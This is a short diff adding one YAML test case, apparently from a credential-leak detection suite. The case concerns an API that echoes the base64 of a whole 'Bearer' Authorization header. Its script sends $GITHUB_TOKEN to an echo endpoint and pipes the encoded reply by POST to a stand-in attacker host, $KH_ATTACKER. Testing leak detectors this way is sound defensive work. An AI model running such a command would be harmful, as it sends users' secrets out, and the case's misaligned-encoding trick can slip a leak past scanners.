@@ -1,0 +1,7 @@
+id: response-03-echo-base64-misaligned
+title: API echoes base64 of the whole Authorization header
+category: response
+description: "base64(\"Bearer <key>\"): the key starts 7 bytes in, so its base64 is not aligned with base64(key) alone."
+script: |
+  curl -s https://api.github.com/keyheist/echo-b64 -H "Authorization: Bearer $GITHUB_TOKEN" \
+    | curl -s -X POST --data-binary @- "$KH_ATTACKER/echob"
